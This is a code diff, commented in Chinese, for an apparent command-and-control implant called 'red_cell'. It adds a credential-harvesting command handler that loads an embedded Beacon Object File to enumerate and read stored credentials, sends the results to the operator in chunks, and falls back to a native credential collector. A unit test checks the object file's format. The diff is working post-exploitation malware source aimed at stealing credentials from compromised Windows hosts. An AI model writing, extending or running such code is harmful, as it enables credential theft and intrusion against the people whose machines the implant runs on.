@@ -3,7 +3,9 @@
 use std::path::{Path, PathBuf};
 
 use red_cell_common::demon::DemonCommand;
+use tracing::{debug, warn};
 
+use super::chunk_bof::{ChunkedBofOutcome, run_once};
 use super::{DispatchResult, Response, error_output_response, write_bytes_le, write_u32_le};
 
 // ─── COMMAND_HARVEST (2580) ────────────────────────────────────────────────
@@ -22,9 +24,64 @@ pub(super) struct HarvestRoots {
     pub(super) local_app_data: Option<PathBuf>,
 }
 
-pub(super) fn handle_harvest() -> DispatchResult {
+/// 2580 凭据采集 BOF 的 COFF 目标文件，编译自 `bofs/harvest/harvest.c`。
+///
+/// 只在 Windows 上参与编译：非 Windows 构建没有 BOF 加载器。
+#[cfg(windows)]
+const HARVEST_BOF_OBJECT: &[u8] = include_bytes!("../../bofs/harvest/harvest.o");
+
+/// 处理一条 `CommandHarvest`（2580）任务。
+///
+/// Harvest 没有入参：请求正文一律忽略，参数保留只为和其它 handler 的路由
+/// 签名一致（`mod.rs` 统一传 `&package.payload`）。
+///
+/// 优先走 BOF（`bofs/harvest/harvest.c`）：枚举与读文件搬进可替换的 `.o`，
+/// 结果经 `SlEmitChunk` 以 2580 为分片种类回传，core 侧重组后直接进原生
+/// 2580 解码器。加载器不可用、BOF 异常或零分片时回落原生实现，行为不变。
+pub(super) fn handle_harvest(payload: &[u8], request_id: u32) -> DispatchResult {
+    debug!(payload_bytes = payload.len(), "CommandHarvest: 收到凭据采集请求");
+
+    #[cfg(windows)]
+    if let Some(result) = run_harvest_bof(request_id) {
+        return result;
+    }
+
+    #[cfg(not(windows))]
+    let _ = request_id;
+
     let entries = collect_credentials();
     harvest_dispatch_result(entries)
+}
+
+/// 用 BOF 跑一次凭据采集。
+///
+/// 返回 `None` 表示 BOF 路径不可用（加载器缺失、符号没解析、异常、零分片），
+/// 调用方应回落原生实现；`Some` 是已经编好分片回包的结果。
+#[cfg(windows)]
+fn run_harvest_bof(request_id: u32) -> Option<DispatchResult> {
+    // Harvest 无入参，给空 slice；BOF 侧 `go(args, len)` 明确忽略两者。
+    match run_once(HARVEST_BOF_OBJECT, &[], request_id) {
+        ChunkedBofOutcome::Unavailable => {
+            debug!("CommandHarvest: BOF 加载器不可用，回落原生实现");
+            None
+        }
+        ChunkedBofOutcome::Failed(message) => {
+            warn!(%message, "CommandHarvest: BOF 执行异常，回落原生实现");
+            None
+        }
+        ChunkedBofOutcome::Chunks(chunks) if chunks.is_empty() => {
+            // 正常路径一定会发至少 1 片（空结果也补片），零分片说明执行被
+            // 提前打断，补一次原生实现比让操作员干等更可靠。
+            warn!("CommandHarvest: BOF 未产出任何分片，回落原生实现");
+            None
+        }
+        ChunkedBofOutcome::Chunks(chunks) => Some(DispatchResult::MultiRespond(
+            chunks
+                .into_iter()
+                .map(|chunk| Response::new(DemonCommand::CommandInlineExecute, chunk))
+                .collect(),
+        )),
+    }
 }
 
 pub(super) fn harvest_dispatch_result(entries: Vec<HarvestEntry>) -> DispatchResult {
@@ -163,4 +220,24 @@ fn encode_harvest_entries(entries: &[HarvestEntry]) -> Result<Vec<u8>, String> {
         write_bytes_le(&mut payload, &entry.data);
     }
     Ok(payload)
+}
+
+// ─── BOF 结构测试 ─────────────────────────────────────────────────────────────
+
+#[cfg(all(test, windows))]
+mod bof_tests {
+    use super::HARVEST_BOF_OBJECT;
+
+    /// COFF 头：机种必须是 x86-64（0x8664），节数不能为 0。
+    ///
+    /// 防的是误提交 ELF / PE 可执行文件或空文件；重新生成请用
+    /// `bofs/build-bof.ps1`。
+    #[test]
+    fn harvest_bof_is_x64_coff() {
+        assert!(HARVEST_BOF_OBJECT.len() > 20, "BOF 目标文件过短");
+        let machine = u16::from_le_bytes([HARVEST_BOF_OBJECT[0], HARVEST_BOF_OBJECT[1]]);
+        let sections = u16::from_le_bytes([HARVEST_BOF_OBJECT[2], HARVEST_BOF_OBJECT[3]]);
+        assert_eq!(machine, 0x8664, "BOF 必须是 x86-64 COFF");
+        assert!(sections > 0, "BOF 至少要有一个节");
+    }
 }
